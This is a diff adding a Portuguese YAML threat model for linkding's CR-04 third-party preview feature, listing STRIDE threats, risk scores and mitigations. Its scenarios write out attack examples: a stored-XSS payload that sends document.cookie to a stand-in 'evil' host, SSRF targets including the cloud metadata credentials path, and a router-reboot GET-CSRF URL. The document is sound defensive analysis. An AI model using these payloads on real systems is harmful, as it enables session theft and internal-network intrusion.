@@ -1,0 +1,396 @@
+# Fonte única das ameaças, riscos e mitigações do CR-04 (secções 3.2, 4.1 e 5).
+# Gerar o Markdown e o CSV:  python3 docs/threats/gen_threats.py
+# Escala de risco: ver scale abaixo (a mesma do AS-IS).
+
+scale:
+  name: "Probabilidade × Impacto (1–5)"
+  probability:
+    1: ["Rara", "Exige capacidades excecionais ou várias condições improváveis (ex.: comprometer uma CA pública)"]
+    2: ["Improvável", "Exige uma condição específica fora do nosso controlo direto (fornecedor comprometido, rede do servidor comprometida, erro grave de configuração)"]
+    3: ["Possível", "Exige um utilizador autenticado com intenção maliciosa, ou um erro de implementação plausível"]
+    4: ["Provável", "Qualquer utilizador autenticado ou qualquer dono de um site guardado consegue, sem pré-condições especiais"]
+    5: ["Quase certa", "Acontece no funcionamento normal, por desenho"]
+  impact:
+    1: ["Insignificante", "Sem efeito visível em dados, serviço ou custo"]
+    2: ["Menor", "Degradação pontual; exposição de dados não sensíveis de um utilizador"]
+    3: ["Moderado", "Indisponibilidade parcial ou temporária; exposição de dados privados de um utilizador; custo limitado"]
+    4: ["Grave", "Sessão/conta de utilizadores comprometida; exposição de dados privados de vários utilizadores; acesso à rede interna; custo significativo"]
+    5: ["Crítico", "Controlo da instância ou da conta de admin; exposição em massa; controlo do servidor"]
+  levels:   # [mínimo, máximo, nome]
+    - [1, 4, "Baixo"]
+    - [5, 9, "Médio"]
+    - [10, 14, "Alto"]
+    - [15, 25, "Crítico"]
+
+threats:
+  - id: T-CR-01
+    stride: I
+    title: "Fuga de URLs privados, internos ou com tokens para o fornecedor"
+    dfd: [DF45, P7, TB6]
+    requirement: CR04-R1
+    scenario: >-
+      Um utilizador guarda https://docs.google.com/document/d/...?usp=sharing&key=..., um link de reset de
+      password, ou http://intranet.empresa.local/rh/. O P7 envia o URL completo ao fornecedor (DF45), que o
+      regista, indexa ou partilha com subcontratados. O token na query string dá acesso ao documento, e os
+      hostnames internos revelam a topologia da rede da organização.
+    existing: "Nenhum. Por desenho, o CR envia todos os URLs. Os bookmarks são privados por omissão, mas isso só vale dentro do linkding."
+    p: 4
+    i: 4
+    mitigations: [M-CR-12, M-CR-13, M-CR-15]
+    p_res: 2
+    i_res: 3
+  - id: T-CR-02
+    stride: I
+    title: "Exposição da API key do fornecedor"
+    dfd: [DS7, P4, DF40, DF42, DF45]
+    requirement: CR04-R4
+    scenario: >-
+      A key fica em texto claro em GlobalSettings (DS7) e por isso em todos os backups e dumps da BD.
+      O formulário de settings volta a escrevê-la no value do input (fica no HTML e na cache do browser
+      do admin). Uma exceção do requests com a key na query string vai para os logs do worker. Quem a obtiver
+      gasta a quota/dinheiro da instância e faz-se passar por ela junto do fornecedor.
+    existing: "Só o superuser vê as settings globais; os logs do Docker não são públicos."
+    p: 3
+    i: 3
+    mitigations: [M-CR-09, M-CR-10]
+    p_res: 1
+    i_res: 3
+  - id: T-CR-03
+    stride: T
+    title: "XSS armazenado através do título, descrição ou categoria devolvidos"
+    dfd: [DF46, DS1, P1, DF3, P2, DF5]
+    requirement: CR04-R3
+    scenario: >-
+      O dono de um site põe no <title> o texto <img src=x onerror=fetch('//evil/'+document.cookie)>. O fornecedor
+      copia-o para o campo title (ou o próprio fornecedor está comprometido) e o P7 grava-o em DS1. Se um template
+      usar |safe ou mark_safe, se o JS do frontend o inserir com innerHTML, ou se um cliente da REST API (extensão) não escapar,
+      o script corre na sessão do utilizador. Com bookmarks partilhados ou públicos, corre também noutros utilizadores e no admin.
+    existing: "Autoescape do Django nos templates. O linkding já trata website_title como texto. Não há Content-Security-Policy nas páginas (ZAP 10038 no pipeline), por isso um XSS que passe não é contido."
+    p: 3
+    i: 4
+    mitigations: [M-CR-03, M-CR-04, M-CR-07]
+    p_res: 1
+    i_res: 4
+  - id: T-CR-04
+    stride: T
+    title: "URL de imagem malicioso: javascript:/data:, IP interno da rede do utilizador"
+    dfd: [DF46, P1, DF3, DF48, EE10]
+    requirement: CR04-R2
+    scenario: >-
+      O fornecedor devolve image_url = "javascript:..." ou "data:text/html,...". Se o template o usar num link
+      ("abrir imagem") há execução de script; num <img src> pode partir o layout. Na opção A, image_url =
+      http://192.168.1.1/cgi-bin/reboot faz o browser de cada utilizador enviar um GET a um equipamento da
+      rede dele (CSRF por GET).
+    existing: "Os browsers modernos não executam javascript: em <img src>. O autoescape não valida esquemas."
+    p: 2
+    i: 4
+    mitigations: [M-CR-05, M-CR-06, M-CR-07]
+    p_res: 1
+    i_res: 3
+  - id: T-CR-05
+    stride: I
+    title: "Tracking dos utilizadores pela imagem carregada pelo browser (opção A)"
+    dfd: [DF48, EE10, EE1]
+    requirement: CR04-R3
+    scenario: >-
+      Cada vez que um utilizador abre a lista de bookmarks, o browser pede as imagens ao host indicado pelo fornecedor.
+      O host fica a saber o IP, o User-Agent, a hora e que bookmarks a pessoa está a ver (um URL de imagem por bookmark).
+      Pode também pôr cookies de terceiros. Uma imagem http numa instância https gera mixed content.
+    existing: "O SecurityMiddleware do Django envia Referrer-Policy: same-origin, por isso o hostname da instância não vai no Referer (confirmado nos cabeçalhos do linkding 1.46.2). O IP e o User-Agent vão. Não há CSP: o ZAP baseline do pipeline dá o alerta 10038 (Medium), por isso nada impede img-src externos."
+    p: 5
+    i: 2
+    mitigations: [M-CR-06, M-CR-07, M-CR-12]
+    p_res: 1
+    i_res: 2
+  - id: T-CR-06
+    stride: E
+    title: "SSRF quando o servidor descarrega a imagem indicada (opção B)"
+    dfd: [DF49, DF50, P7, EE10, DS3]
+    requirement: CR04-R2
+    scenario: >-
+      image_url = http://169.254.169.254/latest/meta-data/iam/security-credentials/, http://localhost:9090/admin/,
+      http://postgres:5432/ ou um URL público que redireciona para um destes. O P7 faz o pedido a partir do container,
+      dentro da rede interna. Mesmo sem ler a resposta (SSRF cego), o tempo de resposta revela portas e serviços
+      e um GET com efeitos laterais é executado. Como o fornecedor muitas vezes copia o og:image da página, qualquer dono de site controla este URL.
+    existing: "O AS-IS tem o mesmo padrão em preview_image_loader.py (o og:image é descarregado pelo servidor sem filtro de IPs; confirmado pelo Semgrep, exceção EX-002). Só guarda a resposta se o Content-Type for imagem."
+    p: 4
+    i: 4
+    mitigations: [M-CR-06, M-CR-08]
+    p_res: 1
+    i_res: 4
+  - id: T-CR-07
+    stride: S
+    title: "MITM ou spoofing do fornecedor"
+    dfd: [DF45, DF46, TB6, DS7]
+    requirement: CR04-R1
+    scenario: >-
+      O admin configura http:// em vez de https://, ou um programador usa verify=False para contornar um erro de certificado,
+      ou o DNS do container é envenenado. Um atacante na rede lê todos os URLs e a API key, e responde com JSON à sua escolha,
+      o que alimenta T-CR-03, T-CR-04 e T-CR-06.
+    existing: "O requests verifica TLS por omissão (bundle certifi)."
+    p: 2
+    i: 4
+    mitigations: [M-CR-08]
+    p_res: 1
+    i_res: 4
+  - id: T-CR-08
+    stride: D
+    title: "Respostas lentas do fornecedor ou do host da imagem bloqueiam os workers"
+    dfd: [P7, P5, DS5, DF46, DF50]
+    requirement: CR04-R5
+    scenario: >-
+      O fornecedor (ou um host de imagem controlado pelo atacante) responde 1 byte a cada 10 s. Sem timeout de leitura,
+      os 2 workers Huey ficam presos e param também favicons e snapshots. Se a chamada fosse síncrona na criação,
+      criar bookmarks deixava de funcionar, o que viola o CR04-R5.
+    existing: "As tarefas já são assíncronas (Huey). O website_loader tem timeout=10, mas o preview_image_loader e o favicon_loader não têm timeout (Semgrep cr04-requests-sem-timeout)."
+    p: 4
+    i: 3
+    mitigations: [M-CR-01, M-CR-02]
+    p_res: 2
+    i_res: 2
+  - id: T-CR-09
+    stride: D
+    title: "Respostas enormes esgotam memória ou disco"
+    dfd: [DF46, DF50, P7, DS1, DS3]
+    requirement: CR04-R2
+    scenario: >-
+      O fornecedor devolve 2 GB de JSON, uma descrição de 50 MB ou uma resposta gzip que descomprime para gigabytes.
+      O resp.json() carrega tudo em memória e o worker morre. Na opção B, imagens enormes enchem data/previews e a BD cresce.
+    existing: "O preview_image_loader do AS-IS limita o tamanho por Content-Length (LD_PREVIEW_MAX_SIZE). O JSON do fornecedor não tem limite."
+    p: 3
+    i: 3
+    mitigations: [M-CR-03, M-CR-06]
+    p_res: 1
+    i_res: 2
+  - id: T-CR-10
+    stride: D
+    title: "Esgotar a quota ou o custo da API"
+    dfd: [P1, P2, DF11, DF12, DS5, P7, DF45]
+    requirement: CR04-R1
+    scenario: >-
+      Um utilizador com token da API cria 100 000 bookmarks num script, importa um ficheiro HTML enorme
+      (a importação agenda previews para todos), ou edita o mesmo bookmark em ciclo (cada edição volta a chamar o fornecedor).
+      Com o fornecedor a falhar, os 5 retries do decorator task() multiplicam as chamadas. A quota acaba
+      para todos os utilizadores, ou chega uma fatura inesperada.
+    existing: "Nenhum: o linkding não tem rate limiting na API nem na importação."
+    p: 4
+    i: 3
+    mitigations: [M-CR-02, M-CR-11, M-CR-12]
+    p_res: 2
+    i_res: 2
+  - id: T-CR-11
+    stride: E
+    title: "Um utilizador sem privilégios de admin altera a configuração ou lê a API key"
+    dfd: [P4, DF40, DF41, DS7, P2]
+    requirement: CR04-R4
+    scenario: >-
+      A nova view/endpoint de configuração esquece a verificação is_superuser (o update_global_settings atual
+      verifica-a, mas um endpoint novo pode não o fazer), ou a key aparece num serializer da REST API. Um utilizador normal muda o URL da
+      API para um servidor seu e passa a receber todos os URLs de todos os utilizadores, mais a key.
+    existing: "As settings globais já exigem is_superuser e têm CSRF do Django."
+    p: 2
+    i: 5
+    mitigations: [M-CR-10, M-CR-15]
+    p_res: 1
+    i_res: 5
+  - id: T-CR-12
+    stride: I
+    title: "Dados de preview de um utilizador visíveis a outro (IDOR / cache partilhada)"
+    dfd: [DS1, P2, P7]
+    requirement: CR04-R3
+    scenario: >-
+      Para poupar quota, as previews são guardadas numa cache por URL partilhada entre utilizadores. O utilizador B
+      vê a preview (título de um documento privado) obtida a partir do bookmark privado do utilizador A. Ou um endpoint
+      novo /api/previews/<id> não filtra por owner.
+    existing: "As queries do linkding filtram por owner (Bookmark.objects.filter(owner=...))."
+    p: 2
+    i: 3
+    mitigations: [M-CR-14, M-CR-11]
+    p_res: 1
+    i_res: 3
+  - id: T-CR-13
+    stride: R
+    title: "Falta de logs de que URLs foram enviados e de quem alterou a key"
+    dfd: [P4, P7, DS7]
+    requirement: CR04-R4
+    scenario: >-
+      Um utilizador pergunta que URLs dele foram enviados ao fornecedor (direito de acesso do RGPD). Ou a key/URL da API
+      é alterada e o admin nega. Sem registo, não há como responder nem atribuir a alteração.
+    existing: "O worker regista em logger.info os URLs das tarefas de favicon e preview, mas não há registo de alterações às settings."
+    p: 4
+    i: 2
+    mitigations: [M-CR-15]
+    p_res: 2
+    i_res: 2
+  - id: T-CR-14
+    stride: T
+    title: "Os dados do fornecedor sobrescrevem dados do utilizador ou criam tags"
+    dfd: [DF47, DS1]
+    requirement: CR04-R3
+    scenario: >-
+      O P7 escreve o título e a descrição do fornecedor por cima dos que o utilizador escreveu, ou converte a categoria
+      em tag automaticamente. O fornecedor (ou o dono do site) passa a controlar tags, que entram em filtros de bundles
+      e em regras de auto-tagging, e o utilizador perde dados.
+    existing: "O padrão do AS-IS já separa website_title/website_description dos campos do utilizador."
+    p: 3
+    i: 2
+    mitigations: [M-CR-16, M-CR-03]
+    p_res: 1
+    i_res: 2
+  - id: T-CR-15
+    stride: D
+    title: "Com o fornecedor em baixo, os retries enchem a fila de tarefas"
+    dfd: [DS5, P5, P7]
+    requirement: CR04-R5
+    scenario: >-
+      O fornecedor está em baixo durante uma importação de 20 000 bookmarks. Cada tarefa falha e é reagendada até 5 vezes com
+      backoff até cerca de 4 h. A fila SQLite (tasks.sqlite3) cresce e os favicons e snapshots ficam horas atrasados. Para o utilizador,
+      o sistema parece avariado, embora a criação continue a funcionar.
+    existing: "Os workers são partilhados por todas as tarefas; não há prioridades."
+    p: 3
+    i: 3
+    mitigations: [M-CR-01, M-CR-02]
+    p_res: 1
+    i_res: 2
+  - id: T-CR-16
+    stride: T
+    title: "SDK ou dependência nova do fornecedor vulnerável ou comprometida"
+    dfd: [P7]
+    requirement: CR04-R1
+    scenario: >-
+      A implementação usa o SDK Python do fornecedor, que traz dependências transitivas novas. Uma versão comprometida
+      (supply chain) ou com CVE corre dentro do worker, com acesso à BD e à API key.
+    existing: "O pipeline da Parte II corre pip-audit e gera SBOM sobre o uv.lock."
+    p: 2
+    i: 4
+    mitigations: [M-CR-17]
+    p_res: 1
+    i_res: 4
+
+mitigations:
+  - id: M-CR-01
+    type: Prevenção
+    title: "Chamada assíncrona e fallback para os mecanismos atuais"
+    detail: >-
+      O pedido ao fornecedor corre só numa tarefa Huey. create_bookmark()/update_bookmark() nunca esperam por ela.
+      Se falhar, preview_status = failed e o bookmark fica com os dados do website_loader e do og:image (CR04-R5).
+    verify: "Teste unitário: com o fornecedor a dar timeout, POST /api/bookmarks/ devolve 201 em < 1 s."
+  - id: M-CR-02
+    type: Prevenção / Contenção
+    title: "Timeouts, circuit breaker e retries limitados"
+    detail: >-
+      timeout=(3, 5) em todos os pedidos (fornecedor e imagem) e prazo total por tarefa. Circuit breaker: após 5 falhas
+      seguidas, deixa de chamar durante 10 min e marca as previews como "indisponível" sem retry. No máximo 2 retries,
+      só para erros transitórios (timeout, 502/503); 4xx nunca tem retry. Aplicar também a favicon_loader e preview_image_loader.
+    verify: "Regra Semgrep cr04-requests-sem-timeout; teste com um mock lento."
+  - id: M-CR-03
+    type: Prevenção
+    title: "Validação estrita da resposta do fornecedor"
+    detail: >-
+      Exigir Content-Type application/json e ler a resposta em stream com limite (ex.: 64 KiB); rejeitar Content-Encoding inesperado.
+      Validar o schema: tipos, comprimentos (título <= 512 como Bookmark.title, descrição <= 2000, categoria <= 64 de [\w -]),
+      sem caracteres de controlo; remover HTML (texto simples). Uma resposta inválida é descartada por inteiro.
+    verify: "Testes com o mock malicioso (payloads XSS, campos gigantes, tipos errados)."
+  - id: M-CR-04
+    type: Prevenção
+    title: "Output encoding em todos os contextos"
+    detail: >-
+      Os campos de preview passam sempre pelo autoescape do Django; proibido usar |safe, mark_safe ou autoescape off com eles
+      e, no frontend JS, innerHTML/unsafeHTML (usar textContent / binding do Lit). A REST API documenta que os campos são texto não confiável.
+    verify: "Regras Semgrep cr04-mark-safe-dados-do-fornecedor e cr04-template-preview-safe; ZAP; revisão manual do frontend."
+  - id: M-CR-05
+    type: Prevenção
+    title: "Allowlist de esquemas para o URL da imagem"
+    detail: >-
+      Só se aceita image_url com esquema https e host válido. javascript:, data:, file:, http: e URLs relativos são descartados.
+      A validação é feita ao gravar (P7) e também ao mostrar (filtro de template), para cobrir dados antigos.
+    verify: "Testes unitários do validador; mock malicioso."
+  - id: M-CR-06
+    type: Prevenção
+    title: "Opção B com proteção SSRF: o servidor descarrega e serve a imagem"
+    detail: >-
+      A imagem é descarregada pelo P7 e servida de data/previews (mesma origem). Antes do pedido: resolver o DNS e recusar IPs
+      privados, loopback, link-local (169.254.0.0/16), CGNAT, multicast e ULA IPv6; ligar ao IP validado (contra DNS
+      rebinding); sem redirects (ou revalidar cada salto); só porta 443; Content-Type image/* da allowlist do linkding e
+      verificação dos magic bytes; tamanho máximo LD_PREVIEW_MAX_SIZE lido em stream. Aplicar o mesmo ao preview_image_loader do AS-IS.
+    verify: "Regra Semgrep cr04-ssrf-url-de-terceiro (sanitizador *safe_url*); testes com 127.0.0.1, 169.254.169.254, redirect 302 para interno."
+  - id: M-CR-07
+    type: Contenção
+    title: "Content-Security-Policy e Referrer-Policy"
+    detail: >-
+      CSP nas páginas do linkding com img-src 'self' data: (possível com a opção B) e script-src sem 'unsafe-inline', o que limita
+      o impacto de um XSS. Se a opção A for mantida: Referrer-Policy no-referrer e loading=lazy nas imagens externas.
+    verify: "ZAP baseline do pipeline (regra 10038): hoje dá Medium no linkding original e deve desaparecer quando a CSP existir."
+  - id: M-CR-08
+    type: Prevenção
+    title: "TLS obrigatório e controlo de egress"
+    detail: >-
+      O formulário só aceita um URL da API https://; verify=True sempre; o host do fornecedor fica fixo na configuração e
+      P7 recusa pedidos a outro host. Ao nível da rede (Docker/firewall), o container só pode sair para os destinos necessários.
+    verify: "Regra Semgrep cr04-requests-verify-false; revisão da configuração do compose."
+  - id: M-CR-09
+    type: Prevenção
+    title: "Gestão da API key como segredo"
+    detail: >-
+      Por preferência: LD_PREVIEW_API_KEY ou LD_PREVIEW_API_KEY_FILE (Docker secret), fora da BD. Se for introduzida na UI: campo só de
+      escrita (nunca é re-renderizado, mostra-se só ****1234), cifrada em repouso, enviada em cabeçalho Authorization (nunca na query string),
+      e um filtro de logging remove-a de logs e de mensagens de erro. Procedimento de rotação documentado.
+    verify: "Regra Gitleaks linkding-preview-api-key; regras Semgrep cr04-segredo-em-logs e cr04-api-key-no-codigo."
+  - id: M-CR-10
+    type: Prevenção
+    title: "Autorização da configuração só para superuser"
+    detail: >-
+      A configuração do fornecedor reutiliza update_global_settings (is_superuser + CSRF). A key nunca aparece em serializers da REST API
+      nem em respostas para não-admins. Testes de autorização: um utilizador normal recebe 403 no POST e não vê o campo.
+    verify: "Testes de autorização no pipeline (estágio de testes)."
+  - id: M-CR-11
+    type: Prevenção / Contenção
+    title: "Rate limiting, quota e cache por URL normalizado"
+    detail: >-
+      Limite por utilizador (ex.: 100 previews/hora) e quota global diária configurável; ao chegar ao limite, a preview fica
+      "adiada" e não há erro. Cache por url_normalized (o campo já existe) para não repetir chamadas, só para URLs públicos (ver M-CR-14).
+      Importações e "refresh" em massa não chamam o fornecedor, ou fazem-no com prioridade baixa.
+    verify: "Teste com 1 000 criações seguidas: número de chamadas ao mock <= limite."
+  - id: M-CR-12
+    type: Prevenção
+    title: "Opt-in global e por utilizador"
+    detail: >-
+      Serviço desligado por omissão. O admin ativa-o a nível global e cada utilizador ativa-o no seu perfil (como enable_preview_images),
+      com um aviso claro de que os URLs são enviados a um terceiro.
+    verify: "Teste: com o opt-in desligado, não há pedidos ao mock."
+  - id: M-CR-13
+    type: Prevenção
+    title: "Não enviar URLs privados ou internos"
+    detail: >-
+      Antes de DF45: não enviar se o host for um IP, localhost, *.local, *.internal ou um domínio configurado como interno, ou se resolver para um IP privado;
+      remover credenciais (user:pass@), fragmento e query string (ou não enviar se tiver parâmetros como token, key, sig, auth, code);
+      permitir excluir bookmarks por tag (ex.: "privado").
+    verify: "Testes unitários do filtro de URLs."
+  - id: M-CR-14
+    type: Prevenção
+    title: "Isolamento dos dados de preview por dono"
+    detail: >-
+      Os campos de preview ficam no próprio Bookmark (por utilizador); todas as queries novas filtram por owner. Uma cache partilhada só
+      guarda respostas de URLs públicos sem query string, e nunca guarda dados de bookmarks marcados como privados.
+    verify: "Teste de autorização com dois utilizadores."
+  - id: M-CR-15
+    type: Deteção
+    title: "Registo de auditoria"
+    detail: >-
+      Log estruturado de cada envio (id do bookmark, utilizador, hash do URL, data, estado, duração) e de cada alteração à configuração do
+      fornecedor (quem, quando, que campo; nunca o valor da key). Retenção definida e acesso só para o admin.
+    verify: "Revisão manual; teste que verifica a entrada de log ao alterar a configuração."
+  - id: M-CR-16
+    type: Prevenção
+    title: "Não sobrescrever dados do utilizador"
+    detail: >-
+      Os dados do fornecedor só vão para os campos preview_* e só são mostrados quando os campos do utilizador estão vazios
+      (o padrão de website_title). A categoria é apresentada como etiqueta só de leitura e nunca é convertida em tag.
+    verify: "Teste: editar um bookmark com título próprio não muda o título."
+  - id: M-CR-17
+    type: Prevenção
+    title: "Sem SDK do fornecedor; supply chain coberta pelo pipeline"
+    detail: >-
+      O cliente usa o requests (já é dependência). Qualquer dependência nova entra no uv.lock e passa pelo pip-audit/OSV-Scanner e pelo SBOM (Syft)
+      no pipeline, com o gate a falhar se tiver vulnerabilidades Critical/High com correção.
+    verify: "Estágio SCA + SBOM do pipeline (Parte II)."
